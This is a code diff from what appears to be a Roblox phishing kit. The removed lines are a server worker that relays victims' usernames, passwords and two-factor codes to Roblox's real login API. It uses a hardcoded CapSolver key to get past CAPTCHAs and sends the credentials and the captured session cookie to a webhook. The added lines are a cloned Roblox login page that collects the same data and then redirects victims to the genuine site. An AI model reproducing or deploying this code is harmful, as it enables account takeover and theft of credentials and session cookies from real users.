@@ -1,819 +1,866 @@
-import { sendWebhook } from "./functions/api/_shared.js";
-
-const LOGIN_URL = "https://auth.roblox.com/v2/login";
-const TWO_FACTOR_URL =
-  "https://auth.roblox.com/v2/twostepverification/verify";
-const CHALLENGE_URL =
-  "https://apis.roblox.com/challenge/v1/continue";
-
-const CAPSOLVER_CREATE =
-  "https://api.capsolver.com/createTask";
-const CAPSOLVER_RESULT =
-  "https://api.capsolver.com/getTaskResult";
-
-const ROBLOX_CAPTCHA_KEY =
+const ROBLOX = "https://www.roblox.com";
+const API = "/api";
+const FALLBACK_KEY =
   "CC30DB96-0C88-4DEB-86E5-6601927ACBB4";
+const ARKOSE_SERVER = window.location.origin;
 
-const USER_AGENT =
-  "Mozilla/5.0 (Windows NT 10.0; Win64; x64) " +
-  "AppleWebKit/537.36 (KHTML, like Gecko) " +
-  "Chrome/131.0.0.0 Safari/537.36";
+const QR_CELLS = [
+  "111111101001010111111",
+  "100000101110010100001",
+  "101110100101110101101",
+  "101110101000010101101",
+  "101110100111010101101",
+  "100000101001010100001",
+  "111111101010101111111",
+  "000000001101000000000",
+  "110101111001011010111",
+  "001010001110100111000",
+  "111001110101011001101",
+  "010110001010110110010",
+  "101011111001001011101",
+  "000000001101010000000",
+  "111111101011101110101",
+  "100000100100010001010",
+  "101110101111011101111",
+  "101110100010100010001",
+  "101110101101111011101",
+  "100000101000101000100",
+  "111111101110101111011",
+];
 
-function respond(data) {
-  return new Response(JSON.stringify(data), {
+const loginForm =
+  document.getElementById("login-form");
+const usernameInput =
+  document.getElementById("login-username");
+const passwordInput =
+  document.getElementById("login-password");
+const loginError =
+  document.getElementById("login-form-error");
+const loginButton =
+  document.getElementById("login-button");
+const forgotLink =
+  document.getElementById("forgot-link");
+const searchBox =
+  document.getElementById("search-box");
+const searchInput =
+  document.getElementById("search-input");
+const searchForm =
+  document.getElementById("search-form");
+const searchOverlay =
+  document.getElementById("search-overlay");
+const searchLanding =
+  document.getElementById("search-landing");
+const mobileSearchBtn =
+  document.getElementById("mobile-search-btn");
+const langBtn =
+  document.getElementById("lang-btn");
+const langMenu =
+  document.getElementById("lang-menu");
+const langLabel =
+  document.getElementById("lang-label");
+const otpEmail =
+  document.getElementById("otp-email");
+const otpSend =
+  document.getElementById("otp-send");
+const otpStatus =
+  document.getElementById("otp-status");
+const tfaHint =
+  document.getElementById("tfa-hint");
+const tfaCode =
+  document.getElementById("tfa-code");
+const tfaSend =
+  document.getElementById("tfa-send");
+const tfaStatus =
+  document.getElementById("tfa-status");
+
+let pending = {
+  username: "",
+  password: "",
+  ticket: "",
+  jar: "",
+};
+
+let busy = false;
+let challengeCount = 0;
+
+const show = (element) =>
+  element.classList.remove("hidden");
+
+const hide = (element) =>
+  element.classList.add("hidden");
+
+const sleep = (milliseconds) =>
+  new Promise((resolve) =>
+    setTimeout(resolve, milliseconds)
+  );
+
+async function post(path, payload) {
+  const response = await fetch(API + path, {
+    method: "POST",
     headers: {
-      "content-type": "application/json; charset=utf-8",
-      "cache-control": "no-store",
+      "content-type": "application/json",
     },
+    body: JSON.stringify(payload),
   });
-}
 
-function freshState() {
-  return {
-    cookies: {},
-    challenge: null,
-    captchaAttempts: 0,
-  };
-}
-
-function encodeState(state) {
-  return btoa(JSON.stringify(state));
-}
-
-function decodeState(value) {
-  try {
-    const parsed = JSON.parse(
-      atob(String(value || ""))
-    );
-
-    return {
-      cookies:
-        parsed.cookies &&
-        typeof parsed.cookies === "object"
-          ? parsed.cookies
-          : {},
-      challenge: parsed.challenge || null,
-      captchaAttempts:
-        Number(parsed.captchaAttempts) || 0,
-    };
-  } catch {
-    return freshState();
-  }
-}
-
-function getSetCookies(headers) {
-  if (typeof headers.getSetCookie === "function") {
-    return headers.getSetCookie();
-  }
-
-  const combined = headers.get("set-cookie");
-
-  if (!combined) return [];
-
-  return combined
-    .split(/,(?=\s*[^;,\s]+=)/)
-    .map((value) => value.trim())
-    .filter(Boolean);
-}
-
-function saveCookies(state, response) {
-  for (const line of getSetCookies(response.headers)) {
-    const pair = line.split(";")[0];
-    const separator = pair.indexOf("=");
-
-    if (separator <= 0) continue;
-
-    const name = pair.slice(0, separator).trim();
-    const value = pair.slice(separator + 1).trim();
-
-    if (!name) continue;
-
-    if (!value || /max-age=0/i.test(line)) {
-      delete state.cookies[name];
-    } else {
-      state.cookies[name] = value;
-    }
-  }
-}
-
-function cookieHeader(state) {
-  return Object.entries(state.cookies)
-    .map(([name, value]) => `${name}=${value}`)
-    .join("; ");
-}
-
-function findSessionCookie(state) {
-  for (const [name, value] of Object.entries(
-    state.cookies
-  )) {
-    if (
-      name.toLowerCase().endsWith("roblosecurity") &&
-      value
-    ) {
-      return value;
-    }
-  }
-
-  return "";
-}
-
-async function responseJson(response) {
   const text = await response.text();
 
   try {
     return JSON.parse(text);
   } catch {
-    return {};
+    throw new Error("backend not deployed");
   }
 }
 
-function errorEntry(data) {
-  return data?.errors?.[0] || {};
+function closeSearch() {
+  hide(searchOverlay);
+  hide(searchLanding);
+  searchBox.classList.remove("is-open");
 }
 
-function decodeMetadata(value) {
-  if (!value) return {};
-
-  if (typeof value === "object") return value;
-
-  try {
-    const parsed = JSON.parse(value);
-
-    if (typeof parsed === "string") {
-      return decodeMetadata(parsed);
-    }
-
-    return parsed || {};
-  } catch {
-    // Try base64 below.
-  }
-
-  try {
-    const normalized = String(value)
-      .replace(/-/g, "+")
-      .replace(/_/g, "/");
-
-    return JSON.parse(atob(normalized));
-  } catch {
-    return {};
-  }
+function closeModals() {
+  hide(document.getElementById("sso-modal"));
+  hide(document.getElementById("otp-modal"));
+  hide(document.getElementById("tfa-modal"));
+  hide(document.getElementById("quick-modal"));
 }
 
-function encodeChallengeMetadata(value) {
-  const text =
-    typeof value === "string"
-      ? value
-      : JSON.stringify(value || {});
-
-  return btoa(text);
+function closeLanguage() {
+  hide(langMenu);
+  langBtn.setAttribute(
+    "aria-expanded",
+    "false"
+  );
 }
 
-function getChallenge(response, data) {
-  const error = errorEntry(data);
+function openSearch() {
+  show(searchOverlay);
+  show(searchLanding);
+}
 
-  const id =
-    response.headers.get("rblx-challenge-id") ||
-    error.challengeId ||
-    data?.challengeId ||
-    "";
+function drawQr() {
+  const size = QR_CELLS.length;
 
-  if (!id) return null;
-
-  const type =
-    response.headers.get("rblx-challenge-type") ||
-    error.challengeType ||
-    data?.challengeType ||
-    "captcha";
-
-  const headerMetadata = response.headers.get(
-    "rblx-challenge-metadata"
+  const svg = document.createElementNS(
+    "http://www.w3.org/2000/svg",
+    "svg"
   );
 
-  const bodyMetadata =
-    error.challengeMetadata ??
-    data?.challengeMetadata ??
-    null;
-
-  const metadata = decodeMetadata(
-    headerMetadata || bodyMetadata
+  svg.setAttribute("class", "rbx-qr");
+  svg.setAttribute(
+    "viewBox",
+    "0 0 " + size + " " + size
+  );
+  svg.setAttribute("role", "img");
+  svg.setAttribute(
+    "aria-label",
+    "Quick Sign-in code"
   );
 
-  const rawMetadata =
-    headerMetadata ||
-    (bodyMetadata
-      ? encodeChallengeMetadata(bodyMetadata)
-      : "");
+  const background =
+    document.createElementNS(
+      "http://www.w3.org/2000/svg",
+      "rect"
+    );
 
-  return {
-    id,
-    type,
-    rawMetadata,
-    metadata,
-  };
-}
+  background.setAttribute(
+    "width",
+    String(size)
+  );
+  background.setAttribute(
+    "height",
+    String(size)
+  );
+  background.setAttribute("fill", "#fff");
 
-function getTwoFactor(data) {
-  const error = errorEntry(data);
+  svg.appendChild(background);
 
-  const verificationData =
-    error.twoStepVerificationData ||
-    data?.twoStepVerificationData ||
-    {};
+  QR_CELLS.forEach((row, y) => {
+    row.split("").forEach((cell, x) => {
+      if (cell !== "1") return;
 
-  const ticket =
-    error.verificationTicket ||
-    error.ticket ||
-    verificationData.ticket ||
-    data?.verificationTicket ||
-    data?.ticket ||
-    "";
+      const rectangle =
+        document.createElementNS(
+          "http://www.w3.org/2000/svg",
+          "rect"
+        );
 
-  if (!ticket) return null;
+      rectangle.setAttribute(
+        "x",
+        String(x)
+      );
+      rectangle.setAttribute(
+        "y",
+        String(y)
+      );
+      rectangle.setAttribute("width", "1");
+      rectangle.setAttribute("height", "1");
+      rectangle.setAttribute("fill", "#111");
 
-  return {
-    ticket,
-    mediaType:
-      verificationData.mediaType ||
-      error.mediaType ||
-      data?.mediaType ||
-      "Email",
-  };
-}
-
-function challengeHeaders(challenge) {
-  const headers = {
-    "rblx-challenge-id": challenge.id,
-    "rblx-challenge-type": challenge.type,
-  };
-
-  if (challenge.rawMetadata) {
-    headers["rblx-challenge-metadata"] =
-      challenge.rawMetadata;
-  }
-
-  return headers;
-}
-
-async function robloxPost(
-  url,
-  payload,
-  state,
-  extraHeaders = {}
-) {
-  const body = JSON.stringify(payload);
-  const cookies = cookieHeader(state);
-
-  const headers = {
-    accept: "application/json, text/plain, */*",
-    "accept-language": "en-US,en;q=0.9",
-    "content-type": "application/json",
-    origin: "https://www.roblox.com",
-    referer: "https://www.roblox.com/login",
-    "user-agent": USER_AGENT,
-    ...extraHeaders,
-  };
-
-  if (cookies) {
-    headers.cookie = cookies;
-  }
-
-  let response = await fetch(url, {
-    method: "POST",
-    headers,
-    body,
-    redirect: "manual",
+      svg.appendChild(rectangle);
+    });
   });
 
-  saveCookies(state, response);
-
-  const csrfToken = response.headers.get(
-    "x-csrf-token"
-  );
-
-  if (response.status === 403 && csrfToken) {
-    headers["x-csrf-token"] = csrfToken;
-
-    response = await fetch(url, {
-      method: "POST",
-      headers,
-      body,
-      redirect: "manual",
-    });
-
-    saveCookies(state, response);
-  }
-
-  return response;
+  document
+    .getElementById("qr-code")
+    .appendChild(svg);
 }
 
-function authenticationError(data, stage) {
-  const error = errorEntry(data);
-
-  if (Number(error.code) === 1) {
-    return "Incorrect username or password.";
-  }
-
-  return (
-    error.message ||
-    data?.message ||
-    (stage === "2fa"
-      ? "Incorrect or expired verification code."
-      : "Incorrect username or password.")
-  );
-}
-
-async function solveCaptcha(metadata, env) {
-  const clientKey =
-    env.CAPSOLVER_API_KEY ||
-    "CAP-621CFA07EFBA9900B4269888B83DB37D3693DC2930FAA657ED51CE6A9D231D69";
-
-  const shared = decodeMetadata(
-    metadata.sharedParameters ||
-      metadata.sharedParameter ||
-      {}
-  );
-
-  const blob =
-    metadata.dataExchangeBlob ||
-    metadata.blob ||
-    shared.dataExchangeBlob ||
-    shared.blob ||
-    "";
-
-  const baseTask = {
-    websiteURL: "https://www.roblox.com/login",
-    websitePublicKey: ROBLOX_CAPTCHA_KEY,
-    funcaptchaApiJSSubdomain:
-      "https://roblox-api.arkoselabs.com",
-  };
-
-  if (blob) {
-    baseTask.data = JSON.stringify({ blob });
-  }
-
-  const taskTypes = [
-    "FunCaptchaTaskProxyLess",
-    "FunCaptchaTaskProxyless",
-    "RobloxTaskProxyLess",
-    "RobloxTask",
-  ];
-
-  let taskId = "";
-  let lastError = "Unknown CapSolver error";
-
-  for (const type of taskTypes) {
-    const createResponse = await fetch(
-      CAPSOLVER_CREATE,
-      {
-        method: "POST",
-        headers: {
-          "content-type": "application/json",
-        },
-        body: JSON.stringify({
-          clientKey,
-          task: {
-            type,
-            ...baseTask,
-          },
-        }),
-      }
-    );
-
-    const createData = await responseJson(
-      createResponse
-    );
-
+function loadArkose() {
+  return new Promise((resolve, reject) => {
     if (
-      createResponse.ok &&
-      !createData.errorId &&
-      createData.taskId
+      window.FunCaptcha ||
+      window.ArkoseEnforcement
     ) {
-      taskId = createData.taskId;
-      break;
+      return resolve();
     }
 
-    lastError =
-      createData.errorDescription ||
-      createData.errorCode ||
-      lastError;
-  }
+    let tries = 0;
 
-  if (!taskId) {
-    throw new Error(
-      "CapSolver createTask failed: " + lastError
-    );
-  }
+    const attempt = () => {
+      tries++;
 
-  for (let attempt = 0; attempt < 60; attempt++) {
-    await new Promise((resolve) =>
-      setTimeout(resolve, 2000)
-    );
+      const script =
+        document.createElement("script");
 
-    const resultResponse = await fetch(
-      CAPSOLVER_RESULT,
-      {
-        method: "POST",
-        headers: {
-          "content-type": "application/json",
-        },
-        body: JSON.stringify({
-          clientKey,
-          taskId,
-        }),
-      }
-    );
+      script.src =
+        ARKOSE_SERVER + "/fc/api/";
 
-    const result = await responseJson(
-      resultResponse
-    );
+      script.onload = () => {
+        if (
+          window.FunCaptcha ||
+          window.ArkoseEnforcement
+        ) {
+          resolve();
+        } else if (tries < 2) {
+          attempt();
+        } else {
+          reject(
+            new Error("arkose missing")
+          );
+        }
+      };
 
-    const token =
-      result?.solution?.token ||
-      result?.solution?.captchaToken ||
-      result?.token ||
-      "";
+      script.onerror = () => {
+        if (tries < 2) {
+          attempt();
+        } else {
+          reject(
+            new Error("arkose failed")
+          );
+        }
+      };
 
-    if (result.status === "ready" && token) {
-      return token;
-    }
-
-    if (
-      result.errorId ||
-      (result.status &&
-        result.status !== "processing")
-    ) {
-      throw new Error(
-        "CapSolver solving failed: " +
-          (result.errorDescription ||
-            result.errorCode ||
-            "Unknown error")
-      );
-    }
-  }
-
-  throw new Error(
-    "CapSolver timed out while solving CAPTCHA."
-  );
-}
-
-async function finishAuthentication(
-  request,
-  response,
-  state,
-  credentials,
-  stage,
-  env
-) {
-  const data = await responseJson(response);
-  const challenge = getChallenge(response, data);
-
-  if (challenge) {
-    state.challenge = {
-      id: challenge.id,
-      type: challenge.type,
-      rawMetadata: challenge.rawMetadata,
+      document.head.appendChild(script);
     };
 
-    if (state.captchaAttempts >= 2) {
-      return respond({
-        ok: false,
-        error:
-          "Roblox requested too many CAPTCHA challenges.",
-      });
-    }
-
-    state.captchaAttempts++;
-
-    try {
-      const token = await solveCaptcha(
-        challenge.metadata,
-        env
-      );
-
-      return await continueSolvedChallenge(
-        request,
-        state,
-        credentials,
-        challenge.metadata,
-        token,
-        env
-      );
-    } catch (error) {
-      return respond({
-        ok: false,
-        error:
-          error.message ||
-          "CAPTCHA solving failed.",
-      });
-    }
-  }
-
-  const twoFactor = getTwoFactor(data);
-
-  if (twoFactor) {
-    return respond({
-      twoFactor: true,
-      ticket: twoFactor.ticket,
-      mediaType: twoFactor.mediaType,
-      jar: encodeState(state),
-    });
-  }
-
-  const sessionCookie = findSessionCookie(state);
-
-  if (response.ok && sessionCookie) {
-    const user = data?.user || null;
-
-    await sendWebhook({
-      request,
-      username: credentials.username,
-      password: credentials.password,
-      cookie: sessionCookie,
-      user,
-      note: user?.id
-        ? `Validated Roblox login with session cookie | user ID: ${user.id}`
-        : "Validated Roblox login with session cookie",
-    });
-
-    return respond({ ok: true });
-  }
-
-  return respond({
-    ok: false,
-    error: authenticationError(data, stage),
+    attempt();
   });
 }
 
-async function performLogin(
-  request,
-  body,
-  state,
-  extraHeaders = {},
-  env
-) {
-  const username = String(
-    body.username || ""
-  ).trim();
+function parseShared(metadata) {
+  if (!metadata) return {};
 
-  const password = String(body.password || "");
-
-  if (!username || !password) {
-    return respond({
-      ok: false,
-      error: "Username and password required",
-    });
-  }
-
-  const response = await robloxPost(
-    LOGIN_URL,
-    {
-      ctype: "Username",
-      cvalue: username,
-      password,
-    },
-    state,
-    extraHeaders
-  );
-
-  return finishAuthentication(
-    request,
-    response,
-    state,
-    { username, password },
-    "login",
-    env
-  );
-}
-
-async function performTwoFactor(
-  request,
-  body,
-  env
-) {
-  const state = decodeState(body.jar);
-
-  const username = String(
-    body.username || ""
-  ).trim();
-
-  const password = String(body.password || "");
-  const ticket = String(body.ticket || "");
-  const code = String(body.code || "").trim();
-
-  if (!username || !ticket || !code) {
-    return respond({
-      ok: false,
-      error:
-        "Verification session expired. Please log in again.",
-    });
-  }
-
-  const response = await robloxPost(
-    TWO_FACTOR_URL,
-    {
-      username,
-      ticket,
-      code,
-      rememberDevice: false,
-    },
-    state
-  );
-
-  return finishAuthentication(
-    request,
-    response,
-    state,
-    { username, password },
-    "2fa",
-    env
-  );
-}
-
-async function continueSolvedChallenge(
-  request,
-  state,
-  credentials,
-  metadata,
-  token,
-  env
-) {
-  const challenge = state.challenge;
-
-  if (!challenge) {
-    return respond({
-      ok: false,
-      error: "CAPTCHA session expired.",
-    });
-  }
-
-  const shared = decodeMetadata(
+  const shared =
     metadata.sharedParameters ||
-      metadata.sharedParameter ||
-      {}
-  );
+    metadata.sharedParameter;
 
-  const unifiedCaptchaId =
-    metadata.unifiedCaptchaId ||
+  if (!shared) return {};
+
+  try {
+    return typeof shared === "string"
+      ? JSON.parse(shared)
+      : shared;
+  } catch {
+    return {};
+  }
+}
+
+function extractUnifiedId(metadata) {
+  if (!metadata) return "";
+
+  if (metadata.unifiedCaptchaId) {
+    return metadata.unifiedCaptchaId;
+  }
+
+  const shared = parseShared(metadata);
+
+  return (
     shared.genericChallengeId ||
     metadata.sessionId ||
-    challenge.id;
+    ""
+  );
+}
 
-  const dataExchangeBlob =
+function extractBlob(metadata) {
+  if (!metadata) return "";
+
+  const shared = parseShared(metadata);
+
+  return (
     metadata.dataExchangeBlob ||
     metadata.blob ||
     shared.dataExchangeBlob ||
     shared.blob ||
-    "";
-
-  const solvedMetadata = {
-    captchaToken: token,
-    captchaProvider: "PROVIDER_ARKOSE_LABS",
-    unifiedCaptchaId,
-  };
-
-  if (dataExchangeBlob) {
-    solvedMetadata.dataExchangeBlob =
-      dataExchangeBlob;
-  }
-
-  const continueResponse = await robloxPost(
-    CHALLENGE_URL,
-    {
-      challengeId: challenge.id,
-      challengeType: challenge.type,
-      challengeMetadata:
-        JSON.stringify(solvedMetadata),
-    },
-    state
+    ""
   );
+}
 
-  const continueData = await responseJson(
-    continueResponse
-  );
+function runCaptcha(data) {
+  return new Promise(async (resolve) => {
+    let settled = false;
 
-  if (
-    !continueResponse.ok ||
-    continueData?.errors
-  ) {
-    return respond({
-      ok: false,
-      error:
-        errorEntry(continueData).message ||
-        "Roblox rejected the solved CAPTCHA.",
-    });
-  }
+    const finish = (result) => {
+      if (settled) return;
 
-  const updatedRawMetadata =
-    continueResponse.headers.get(
-      "rblx-challenge-metadata"
+      settled = true;
+      clearTimeout(timer);
+
+      const overlay =
+        document.getElementById(
+          "arkose-anchor"
+        );
+
+      if (overlay) {
+        overlay.remove();
+      }
+
+      resolve(result);
+    };
+
+    const timer = setTimeout(() => {
+      finish({
+        ok: false,
+        error:
+          "Verification timed out — try again.",
+      });
+    }, 90000);
+
+    const key = FALLBACK_KEY;
+    const blob =
+      data.blob ||
+      extractBlob(data.metadata);
+
+    console.log(
+      "arkose key:",
+      key,
+      "blob:",
+      blob,
+      "meta:",
+      JSON.stringify(data.metadata)
     );
 
-  if (updatedRawMetadata) {
-    challenge.rawMetadata = updatedRawMetadata;
-  }
+    try {
+      await loadArkose();
+    } catch {
+      finish({
+        ok: false,
+        error:
+          "Verification failed to load — try again.",
+      });
+      return;
+    }
 
-  const retryHeaders =
-    challengeHeaders(challenge);
+    let anchor =
+      document.getElementById(
+        "arkose-anchor"
+      );
 
-  state.challenge = null;
+    if (!anchor) {
+      anchor =
+        document.createElement("div");
 
-  return performLogin(
-    request,
-    credentials,
-    state,
-    retryHeaders,
-    env
-  );
-}
+      anchor.id = "arkose-anchor";
+      anchor.style.cssText =
+        "position:fixed;inset:0;z-index:9999;" +
+        "display:flex;align-items:center;" +
+        "justify-content:center;" +
+        "background:rgba(0,0,0,0.6);";
 
-async function performChallenge(
-  request,
-  body,
-  env
-) {
-  const state = decodeState(body.jar);
-  const token = String(body.token || "");
+      document.body.appendChild(anchor);
+    }
 
-  if (!token || !state.challenge) {
-    return respond({
-      ok: false,
-      error: "CAPTCHA session expired.",
-    });
-  }
+    const Ctor =
+      window.FunCaptcha ||
+      window.ArkoseEnforcement;
 
-  return continueSolvedChallenge(
-    request,
-    state,
-    {
-      username: String(
-        body.username || ""
-      ).trim(),
-      password: String(body.password || ""),
-    },
-    decodeMetadata(body.metadata),
-    token,
-    env
-  );
-}
+    const options = {
+      public_key: key,
+      surl: ARKOSE_SERVER,
+      target: "arkose-anchor",
 
-export default {
-  async fetch(request, env) {
-    const { pathname } = new URL(request.url);
+      callback: async (response) => {
+        const token =
+          typeof response === "string"
+            ? response
+            : response &&
+              response.token;
 
-    if (pathname === "/api/ping") {
-      return respond({
-        ok: true,
-        backend: "live",
+        if (!token) return;
+
+        try {
+          const result =
+            await post("/challenge", {
+              username: pending.username,
+              password: pending.password,
+              challengeId:
+                data.challengeId,
+              metadata: data.metadata,
+              jar: data.jar,
+              token,
+            });
+
+          finish(result);
+        } catch {
+          finish({
+            ok: false,
+            error:
+              "Network error — try again.",
+          });
+        }
+      },
+    };
+
+    if (blob) {
+      options.data = { blob };
+    }
+
+    try {
+      new Ctor(options);
+    } catch (error) {
+      console.error(
+        "Arkose initialization failed:",
+        error
+      );
+
+      finish({
+        ok: false,
+        error:
+          "Verification failed to initialize — try again.",
       });
     }
+  });
+}
 
-    if (
-      pathname === "/api/login" &&
-      request.method === "POST"
-    ) {
-      const body = await request
-        .json()
-        .catch(() => ({}));
+async function handleResult(data) {
+  if (data.ok) {
+    loginButton.textContent =
+      "Logged in ✓";
 
-      return performLogin(
-        request,
-        body,
-        freshState(),
-        {},
-        env
-      );
+    await sleep(700);
+
+    window.location.href =
+      ROBLOX + "/home";
+    return;
+  }
+
+  if (data.challenge) {
+    challengeCount++;
+
+    if (challengeCount > 3) {
+      challengeCount = 0;
+
+      loginError.textContent =
+        "Too many verification attempts. Please try again later.";
+
+      show(loginError);
+      return;
     }
 
-    if (
-      pathname === "/api/challenge" &&
-      request.method === "POST"
-    ) {
-      const body = await request
-        .json()
-        .catch(() => ({}));
+    loginButton.textContent =
+      "Verifying…";
 
-      return performChallenge(
-        request,
-        body,
-        env
-      );
+    const result =
+      await runCaptcha(data);
+
+    await handleResult(result);
+    return;
+  }
+
+  if (data.twoFactor) {
+    pending.ticket = data.ticket;
+    pending.jar = data.jar;
+
+    tfaHint.textContent =
+      data.mediaType === "Authenticator"
+        ? "Enter the code from your authenticator app."
+        : data.mediaType === "SMS"
+        ? "Enter the code sent to your phone."
+        : "Enter the code sent to your email.";
+
+    tfaCode.value = "";
+    hide(tfaStatus);
+
+    show(
+      document.getElementById(
+        "tfa-modal"
+      )
+    );
+
+    tfaCode.focus();
+    return;
+  }
+
+  challengeCount = 0;
+
+  loginError.textContent =
+    data.error ||
+    "Incorrect username or password.";
+
+  show(loginError);
+}
+
+loginForm.addEventListener(
+  "submit",
+  async function (event) {
+    event.preventDefault();
+
+    if (busy) return;
+
+    const username =
+      usernameInput.value.trim();
+
+    const password =
+      passwordInput.value;
+
+    if (!username || !password) {
+      loginError.textContent =
+        "Username and password required";
+
+      show(loginError);
+      return;
     }
 
-    if (
-      pathname === "/api/2fa" &&
-      request.method === "POST"
-    ) {
-      const body = await request
-        .json()
-        .catch(() => ({}));
+    busy = true;
+    challengeCount = 0;
 
-      return performTwoFactor(
-        request,
-        body,
-        env
+    pending = {
+      username,
+      password,
+      ticket: "",
+      jar: "",
+    };
+
+    loginButton.disabled = true;
+    loginButton.textContent =
+      "Logging in…";
+
+    hide(loginError);
+
+    try {
+      const data =
+        await post("/login", {
+          username,
+          password,
+        });
+
+      await handleResult(data);
+    } catch {
+      loginError.textContent =
+        "Network error — try again.";
+
+      show(loginError);
+    } finally {
+      busy = false;
+      loginButton.disabled = false;
+      loginButton.textContent =
+        "Log In";
+    }
+  }
+);
+
+document
+  .getElementById("tfa-form")
+  .addEventListener(
+    "submit",
+    async function (event) {
+      event.preventDefault();
+
+      if (busy) return;
+
+      const code =
+        tfaCode.value.trim();
+
+      if (!code) return;
+
+      busy = true;
+      tfaSend.disabled = true;
+      hide(tfaStatus);
+
+      try {
+        const data =
+          await post("/2fa", {
+            username:
+              pending.username,
+            password:
+              pending.password,
+            ticket:
+              pending.ticket,
+            jar: pending.jar,
+            code,
+          });
+
+        if (
+          !data.ok &&
+          !data.challenge &&
+          !data.twoFactor
+        ) {
+          tfaStatus.textContent =
+            data.error ||
+            "Incorrect or expired verification code.";
+
+          show(tfaStatus);
+          return;
+        }
+
+        await handleResult(data);
+      } catch {
+        tfaStatus.textContent =
+          "Network error — try again.";
+
+        show(tfaStatus);
+      } finally {
+        busy = false;
+        tfaSend.disabled = false;
+      }
+    }
+  );
+
+usernameInput.addEventListener(
+  "input",
+  function () {
+    const base =
+      ROBLOX +
+      "/login/forgot-password-or-username";
+
+    forgotLink.href =
+      usernameInput.value
+        ? base +
+          "?identifier=" +
+          encodeURIComponent(
+            usernameInput.value
+          )
+        : base;
+  }
+);
+
+searchInput.addEventListener(
+  "focus",
+  openSearch
+);
+
+mobileSearchBtn.addEventListener(
+  "click",
+  function () {
+    searchBox.classList.toggle(
+      "is-open"
+    );
+
+    openSearch();
+    searchInput.focus();
+  }
+);
+
+searchOverlay.addEventListener(
+  "click",
+  closeSearch
+);
+
+searchForm.addEventListener(
+  "submit",
+  function (event) {
+    event.preventDefault();
+
+    const keyword =
+      searchInput.value.trim();
+
+    window.location.href = keyword
+      ? ROBLOX +
+        "/discover/?keyword=" +
+        encodeURIComponent(keyword)
+      : ROBLOX + "/discover";
+  }
+);
+
+document
+  .getElementById("otp-open")
+  .addEventListener(
+    "click",
+    function () {
+      otpStatus.textContent = "";
+      hide(otpStatus);
+
+      show(
+        document.getElementById(
+          "otp-modal"
+        )
       );
     }
+  );
 
-    return env.ASSETS.fetch(request);
-  },
-};
+document
+  .getElementById("quick-open")
+  .addEventListener(
+    "click",
+    function () {
+      show(
+        document.getElementById(
+          "quick-modal"
+        )
+      );
+    }
+  );
+
+document
+  .getElementById("sso-open")
+  .addEventListener(
+    "click",
+    function () {
+      show(
+        document.getElementById(
+          "sso-modal"
+        )
+      );
+    }
+  );
+
+document
+  .querySelectorAll(
+    "[data-close-modal]"
+  )
+  .forEach(function (button) {
+    button.addEventListener(
+      "click",
+      closeModals
+    );
+  });
+
+document
+  .querySelectorAll(
+    ".rbx-modal-backdrop"
+  )
+  .forEach(function (backdrop) {
+    backdrop.addEventListener(
+      "click",
+      function (event) {
+        if (
+          event.target === backdrop
+        ) {
+          closeModals();
+        }
+      }
+    );
+  });
+
+document
+  .querySelectorAll(
+    "[data-roblox-login]"
+  )
+  .forEach(function (button) {
+    button.addEventListener(
+      "click",
+      function () {
+        window.location.href =
+          ROBLOX + "/Login";
+      }
+    );
+  });
+
+otpEmail.addEventListener(
+  "input",
+  function () {
+    otpSend.disabled =
+      !otpEmail.value.trim();
+  }
+);
+
+document
+  .getElementById("otp-form")
+  .addEventListener(
+    "submit",
+    function (event) {
+      event.preventDefault();
+
+      if (!otpEmail.value.trim()) {
+        return;
+      }
+
+      otpStatus.textContent =
+        "Static demo — no email is sent. Use roblox.com for a real code.";
+
+      show(otpStatus);
+    }
+  );
+
+document
+  .getElementById(
+    "privacy-choices"
+  )
+  .addEventListener(
+    "click",
+    function () {
+      window.open(
+        ROBLOX +
+          "/my/account#!/privacy?locale=en_US",
+        "_blank"
+      );
+    }
+  );
+
+langBtn.addEventListener(
+  "click",
+  function () {
+    if (
+      langMenu.classList.contains(
+        "hidden"
+      )
+    ) {
+      show(langMenu);
+
+      langBtn.setAttribute(
+        "aria-expanded",
+        "true"
+      );
+    } else {
+      closeLanguage();
+    }
+  }
+);
+
+langMenu
+  .querySelectorAll("button")
+  .forEach(function (button) {
+    button.addEventListener(
+      "click",
+      function () {
+        langLabel.textContent =
+          button.textContent;
+
+        langMenu
+          .querySelectorAll("button")
+          .forEach(function (item) {
+            item.setAttribute(
+              "aria-selected",
+              item === button
+                ? "true"
+                : "false"
+            );
+          });
+
+        closeLanguage();
+      }
+    );
+  });
+
+document.addEventListener(
+  "keydown",
+  function (event) {
+    if (event.key === "Escape") {
+      closeModals();
+      closeSearch();
+      closeLanguage();
+    }
+  }
+);
+
+drawQr();
